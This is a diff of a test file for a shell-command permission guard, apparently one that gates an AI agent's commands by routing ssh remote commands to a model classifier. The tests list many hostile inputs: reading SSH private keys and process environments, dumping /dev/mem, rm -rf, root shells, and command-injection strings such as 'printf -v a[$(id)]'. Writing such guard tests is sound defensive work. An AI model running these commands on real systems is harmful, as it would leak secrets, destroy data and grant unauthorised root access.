+      // (Project review 7, rounds 283-285: the fixture holds a link out, `pr`, so every npm-family script run there is
+      // the decider's before any write; `make` keeps a project runner in the check.)
+      for (const [target, then] of [[path.join(f.dir, ".husky", "helper.sh"), "./run.sh"], [path.join(f.dir, ".husky", "helper.sh"), "make"], [path.join(f.dir, "opencode.json"), "./run.sh"], [path.join(f.dir, ".git", "b10.sh"), "make"]]) {
         const s = new SessionState(f.dir);
         const d = decideFile(guard, s, f.dir, target);
         assert.equal(d?.effect, "ask", target);
@@ -9094,4 +9039,101 @@ describe("r4 step 7: a /proc glob built at run time", () => {
   for (const c of ["ls /proc/cpuinfo", "cat /proc/$$/status"]) test(`r4 step 7: as before: ${JSON.stringify(c)}`, async () => {
     assert.ok(await decide(c));
   });
+});
+
+
+// (Project review 7, round 114, the maintainer's decision: ssh with only harmless options of its own
+// and a remote command goes to the model, which reads the remote command; these asked before.)
+describe("round 114: ssh with harmless options goes to the model", () => {
+  expectEffect("classify", [
+    "ssh lab 'ps -o pid=X,environ'",
+    "ssh other uptime",
+    "ssh lab make",
+    "ssh lab 'cargo test'",
+    "ssh lab 'cat $(echo /etc/passwd)'",
+    "ssh lab 'ls > /tmp/x'",
+    "ssh lab 'systemctl restart nginx'",
+    "ssh lab 'ip route add 10.0.0.0/8 dev eth0'",
+    "ssh lab 'journalctl --vacuum-time=1s'",
+    "ssh lab 'sudo -u root bash'",
+    "ssh lab 'rm -rf /srv/data'",
+    "ssh lab 'cat ~/.ssh/id_ed25519'",
+    "ssh lab 'sudo uniq /dev/null /etc/passwd'",
+    "ssh lab 'sort -o /etc/hosts /etc/hosts'",
+    "ssh lab 'tree -o /tmp/x'",
+    "ssh lab 'rg --pre /tmp/x.sh foo /'",
+    "ssh lab 'sudo date -s 2020-01-01'",
+    "ssh lab 'sudo hostname pwned'",
+    "ssh lab 'sudo dmesg -C'",
+    "ssh lab 'sudo ss -K dst 10.0.0.1'",
+    "ssh lab 'find / -name x -delete'",
+    "ssh lab 'sort --compress-program=sh /etc/hosts'",
+    "ssh lab 'ip -batch /tmp/x'",
+    "ssh lab 'sort --out=/etc/hosts /etc/hosts'",
+    "ssh lab 'sort --compress-prog=sh /etc/hosts'",
+    "ssh lab 'systemctl -p status restart nginx'",
+    "ssh lab 'date --se=2020-01-01'",
+    "ssh lab 'date -us2020-01-01'",
+    "ssh lab 'sudo dmesg --cle'",
+    "ssh lab 'ss --kil dst 10.0.0.1'",
+    "ssh lab 'tree -ao /tmp/x'",
+    "ssh lab 'journalctl --rot'",
+    "ssh lab 'ip l s eth0 down'",
+    "ssh lab 'ip link set eth0 down'",
+    "ssh root@lab uptime",
+    "ssh -l root lab uptime",
+    "ssh lab 'cat /etc/hostname; echo $HOME'",
+    "ssh lab uptime '&' reboot",
+    "ssh lab 'printf -v '\"'\"'a[$(id)]'\"'\"' x'",
+    "ssh lab 'test -v '\"'\"'a[$(id)]'\"'\"",
+    "ssh lab 'printf -v x y'",
+    "ssh lab 'test -v x'",
+    "ssh lab '[ -v x ]'",
+    "ssh lab 'echo '\"'\"'$(id)'\"'\"",
+    "ssh lab 'test -N /etc/passwd'",
+    "ssh lab 'grep -r \"\" /home/admin'",
+    "ssh lab 'sudo grep -R x /root'",
+    "ssh lab 'grep --include=id_rsa -e x /home'",
+    "ssh lab 'rg x /etc'",
+    "ssh lab 'rg --hidden --files /home/admin'",
+    "ssh lab 'sudo rg \"\" /root'",
+    "ssh lab 'ps auxe'",
+    "ssh lab 'ps e'",
+    "ssh lab 'ps -e -o environ='",
+    "ssh lab 'sudo ps -e -o environ='",
+    "ssh lab 'ps -o pid,environ'",
+    "ssh lab 'ps -o pid= -o environ='",
+    "ssh lab 'ps -o pid=X -o environ'",
+    "ssh lab 'ps -o \"pid=a b,environ\"'",
+    "ssh lab 'ps -oenviron'",
+    "ssh lab 'ps -eo pid,environ'",
+    "ssh lab 'ps -eoenviron'",
+    "ssh lab 'ps -O environ'",
+    "ssh lab 'ps --format environ'",
+    "ssh lab 'ps --format=pid,environ'",
+    "ssh lab 'ps axo pid,environ'",
+    "ssh lab 'ps o environ'",
+    "ssh lab 'ps eww'",
+    "ssh lab 'ps aux e'",
+    "ssh lab 'ps -e --sort environ'",
+    "ssh lab 'ps -o \"%p %a\"'",
+    "ssh lab 'ps -o pid -o'",
+    "ssh lab 'sudo head -c 1000 /proc/kcore'",
+    "ssh lab 'sudo cat /dev/sda'",
+    "ssh lab 'sudo cat /dev/mem'",
+    "ssh lab 'sudo tail -c 100 /proc/1/mem'",
+    "ssh lab 'sudo grep -a PASS /proc/1/environ'",
+    "ssh lab 'sudo cat /proc/self/../1/environ'",
+    "ssh lab 'cat /proc//1/environ'",
+    "ssh lab 'sort /dev/sda1'",
+    "ssh lab 'sudo cat /proc/net/../1/environ'",
+    "ssh lab 'cat ../../dev/sda'",
+    "ssh lab 'journalctl -o \"x y\"'",
+    "ssh lab 'systemctl status nginx -o nosuchformat'",
+    "ssh lab 'journalctl --file /tmp/x'",
+    "ssh lab 'journalctl -D /tmp/x'",
+    "ssh lab 'systemctl -H other status'",
+    "ssh lab 'systemctl -M other status'",
+    "ssh lab 'find / -fprintf /tmp/x %p'",
+  ]);
 });
